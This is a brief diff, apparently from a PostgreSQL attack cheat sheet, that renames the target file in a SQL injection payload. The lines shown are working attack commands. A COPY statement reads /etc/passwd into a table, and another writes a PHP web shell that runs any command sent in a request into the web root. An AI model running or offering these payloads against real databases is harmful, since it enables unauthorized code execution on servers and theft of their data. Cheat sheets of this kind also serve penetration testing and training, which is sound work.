@@ -64,5 +64,5 @@ COPY read_file FROM '/etc/passwd';
 SELECT * FROM read_file;
 
 -- Write File (Webshell)
-COPY (SELECT '<?php system($_REQUEST["cmd"]); ?>') TO '/var/www/html/shell.php';
+COPY (SELECT '<?php system($_REQUEST["cmd"]); ?>') TO '/var/www/html/webshell.php';
 ```
